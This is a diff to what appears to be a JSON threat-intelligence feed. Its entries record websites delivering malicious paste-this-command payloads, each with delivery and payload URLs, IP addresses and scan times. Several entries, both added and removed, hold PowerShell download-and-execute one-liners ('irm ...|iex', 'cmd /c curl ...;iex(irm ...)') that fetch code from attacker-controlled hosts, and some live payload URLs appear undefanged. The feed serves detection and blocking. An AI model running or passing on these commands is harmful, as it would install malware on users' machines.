@@ -1,5 +1,80 @@
 [
   {
+    "UrlDomain": "m.betper79.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=5557"
+    ],
+    "IP": [
+      "104.21.9.67"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=5557|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=5557|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=5557|iex"
+    ],
+    "ReportId": "cmxgkgj4x00380omlxkokh9f8",
+    "ScannedAt": "2026-12-09T20:14:08.915000+00:00"
+  },
+  {
+    "UrlDomain": "m.odeonbet70.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=07ce"
+    ],
+    "IP": [
+      "172.67.129.138"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=07ce|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=07ce|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=07ce|iex"
+    ],
+    "ReportId": "cmxgk5yf900090omlg9xs2yq4",
+    "ScannedAt": "2026-12-09T20:05:55.628000+00:00"
+  },
+  {
+    "UrlDomain": "newviraltips.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "IP": [
+      "172.67.162.143"
+    ],
+    "Related": [
+      {
+        "Value": "ehoieaeetoold.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "ReportId": "cmxgj1w3o071r0omlfclbphpf",
+    "ScannedAt": "2026-12-09T19:34:46.727000+00:00"
+  },
+  {
     "UrlDomain": "www.binethgallery.com",
     "DeliveryUrl": [
       "umttlsche01.cc"
@@ -9530,27 +9605,5 @@
     ],
     "ReportId": "cmx565t9h028a0omlsbe8o3og",
     "ScannedAt": "2026-12-01T20:48:26.783000+00:00"
-  },
-  {
-    "UrlDomain": "fastnetconnect.net",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
-    ],
-    "IP": [
-      "160.153.0.59"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
-    ],
-    "ReportId": "cmx54xmzs02590oml6t446qgg",
-    "ScannedAt": "2026-12-01T20:14:05.802000+00:00"
   }
 ]
